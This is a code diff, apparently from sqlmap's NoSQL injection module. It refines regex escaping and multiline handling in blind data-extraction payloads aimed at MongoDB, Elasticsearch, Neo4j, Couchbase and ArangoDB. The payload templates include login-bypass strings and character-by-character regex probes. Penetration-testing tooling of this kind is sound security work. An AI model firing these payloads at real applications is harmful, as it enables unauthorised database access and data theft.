@@ -58,8 +58,9 @@ NOSQL_DUMP_LIMIT = 4096
 # back only alongside real URI-marker (`*`) path mutation through sqlmap's URI machinery.
 NOSQL_PLACES = (PLACE.GET, PLACE.POST, PLACE.CUSTOM_POST, PLACE.COOKIE)
 
-# Lucene regexp metacharacters (Elasticsearch/Solr) requiring escaping in built patterns
-LUCENE_META = set('.?+*|(){}[]"\\/')
+# Lucene regexp metacharacters (Elasticsearch/Solr) requiring escaping in built patterns (Note: '#@&<>~' are
+# the optional operators, turned on by default - e.g. an unescaped '@' stands for "any string")
+LUCENE_META = set('.?+*|(){}[]"\\/#@&<>~')
 
 # Java regexp metacharacters (Cypher/AQL =~) requiring escaping in built patterns
 JAVA_META = set('.?+*|(){}[]^$\\/')
@@ -73,6 +74,11 @@ ERROR_SIGNATURES = (
     ("InfluxDB", ("error parsing query", "unable to parse")),
     ("HBase/Phoenix", ("org.apache.phoenix", "phoenixparserexception", "org.apache.hadoop.hbase")),
 )
+
+# Placeholder for a recovered character outside of the printable-ASCII range (rendered as '?') and the regexp
+# that matches it - a literal '?' in the known prefix would make the probes for all the following ones fail
+UNKNOWN_CHAR = '\x00'
+UNKNOWN_CHAR_REGEX = "[^ -~]"
 
 _UNSET = object()
 
@@ -103,16 +109,20 @@ Vector.__new__.__defaults__ = (None, None, None, None, True, None)
 def _encode(value):
     return _urllib.parse.quote(value, safe="")
 
+def _escape(value, meta):
+    return "".join(UNKNOWN_CHAR_REGEX if _ == UNKNOWN_CHAR else ("\\" + _ if _ in meta else _) for _ in value)
+
 def _lucene(value):
-    return "".join(("\\" + _ if _ in LUCENE_META else _) for _ in value)
+    return _escape(value, LUCENE_META)
 
 def _javaEscape(value):
-    return "".join(("\\" + _ if _ in JAVA_META else _) for _ in value)
+    return _escape(value, JAVA_META)
 
 def _quoted(regex):
     # double every backslash so a regexp survives a single-quoted string literal (Cypher/AQL/N1QL),
     # whose own backslash processing would otherwise strip one level before the engine parses it
-    return regex.replace("\\", "\\\\")
+    # (Note: a quote would terminate the literal, hence its regexp escape sequence)
+    return regex.replace("'", "\\x27").replace("\\", "\\\\")
 
 def _isJsonBody():
     return kb.postHint in (POST_HINT.JSON, POST_HINT.JSON_LIKE)
@@ -766,7 +776,8 @@ def _whereDump(place, parameter, bound, threshold):
 
 def _classChar(ordinal):
     char = chr(ordinal)
-    return ("\\" + char) if char in "]\\^-" else char       # escape the char-class metacharacters
+    # escape the char-class metacharacters (Note: '[' opens a nested class in Java/ICU, while '/' ends a Lucene regexp)
+    return ("\\" + char) if char in "[]\\^-/" else char
 
 def _klass(low, high):
     # a regexp character class spanning the codepoints [low, high] (single member when low == high)
@@ -782,7 +793,7 @@ def _enumField(place, parameter, template, payloadFor, strict=False, falseModel=
     response) enables relative true/false classification so an unrelated page is UNKNOWN, not false."""
 
     return _extract(template, lambda value: _fetchValue(place, parameter, value),
-                    lambda n: payloadFor(".{%d,}" % n),
+                    lambda n: payloadFor("(?s).{%d,}" % n),
                     lambda known, klass: payloadFor(_quoted(_javaEscape(known) + klass)),
                     strict=strict, falseModel=falseModel)
 
@@ -874,7 +885,7 @@ def _cypherDump(place, parameter):
             if nodeId is None:
                 break
             record = _enumDump(place, parameter,
-                               lambda expr, rb, k=nodeId: "%s' OR id(u)=%d AND %s =~ '^%s.*" % (NOSQL_SENTINEL, k, expr, rb),
+                               lambda expr, rb, k=nodeId: "%s' OR id(u)=%d AND %s =~ '(?s)^%s.*" % (NOSQL_SENTINEL, k, expr, rb),
                                lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n))
             if record:
                 cols, values, _b, recComplete = record         # each field bound to the SAME node by id(u)=k
@@ -989,7 +1000,7 @@ def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=Fal
         for _ in xrange(low):
             lo, hi = NOSQL_CHAR_MIN, NOSQL_CHAR_MAX
             if not truth(charValue(retVal, _klass(lo, hi))):
-                retVal += '?'                                   # character outside the printable-ASCII range
+                retVal += UNKNOWN_CHAR                          # character outside the printable-ASCII range
                 continue
             while lo < hi:
                 mid = (lo + hi) // 2
@@ -1006,7 +1017,7 @@ def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=Fal
             raise
         return None
 
-    return retVal
+    return retVal.replace(UNKNOWN_CHAR, '?')
 
 def _resolve(place, parameter, key):
     """Tries each NoSQL dialect in turn; the first that detects fixes the back-end and the extraction
@@ -1021,7 +1032,7 @@ def _resolve(place, parameter, key):
         return Vector(_fingerprintMongo(place, parameter),
                       lambda value: _fetch(place, parameter, "$regex", value),
                       lambda n: "(?s)^.{%d,}$" % n,   # (?s): a value containing '\n' must still match its own length (else the $-anchored probe fails for every n -> empty result)
-                      lambda known, klass: "^%s%s" % (re.escape(known), klass),
+                      lambda known, klass: "^%s%s" % (_javaEscape(known), klass),
                       template=template, bypass='{"$ne": null}', falseModel=falseModel)
 
     template = _detectES(place, parameter)
@@ -1061,7 +1072,7 @@ def _resolve(place, parameter, key):
                 cbFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' OR (%sREGEXP_CONTAINS(%s, '^%s')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, NOSQL_SENTINEL)))
                 return Vector("Couchbase",
                               lambda value: _fetchValue(place, parameter, value),
-                              lambda n: "%s' OR (%sREGEXP_CONTAINS(%s, '^.{%d,}')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, n),
+                              lambda n: "%s' OR (%sREGEXP_CONTAINS(%s, '(?s)^.{%d,}')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, n),
                               lambda known, klass: "%s' OR (%sREGEXP_CONTAINS(%s, '^%s')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, _quoted(_javaEscape(known) + klass)),
                               template=template, bypass="' OR '1'='1",
                               dump=lambda: _enumDump(place, parameter,
@@ -1077,7 +1088,7 @@ def _resolve(place, parameter, key):
 
         return Vector("Neo4j", None, None, None, template=template, bypass="' OR '1'='1",
                       dump=lambda: _cypherDump(place, parameter) or _enumDump(place, parameter,
-                                             lambda expr, rb: "%s' OR %s%s =~ '^%s.*" % (NOSQL_SENTINEL, constraint, expr, rb),
+                                             lambda expr, rb: "%s' OR %s%s =~ '(?s)^%s.*" % (NOSQL_SENTINEL, constraint, expr, rb),
                                              lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n)))
 
     template = _detectAQL(place, parameter)
@@ -1104,7 +1115,7 @@ def _resolve(place, parameter, key):
         aqlFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' || (%s%s =~ '^%s') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, NOSQL_SENTINEL)))
         return Vector("ArangoDB",
                       lambda value: _fetchValue(place, parameter, value),
-                      lambda n: "%s' || (%s%s =~ '^.{%d,}') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, n),
+                      lambda n: "%s' || (%s%s =~ '(?s)^.{%d,}') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, n),
                       lambda known, klass: "%s' || (%s%s =~ '^%s') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, _quoted(_javaEscape(known) + klass)),
                       template=template, bypass="' || '1'=='1",
                       dump=lambda: _enumDump(place, parameter,
@@ -1119,7 +1130,7 @@ def _resolve(place, parameter, key):
         if dbms == "Neo4j":                                     # bind the dump to the injected numeric field (e.g. u.id = 1)
             value = (_originalValue(place, parameter) or "1").strip()
             dump = lambda: _enumDump(place, parameter,
-                                     lambda expr, rb: "%s AND (%s =~ '^%s.*')" % (value, expr, rb),
+                                     lambda expr, rb: "%s AND (%s =~ '(?s)^%s.*')" % (value, expr, rb),
                                      lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n))
         return Vector(dbms, None, None, None, template=template, bypass=bypass, dump=dump)
 
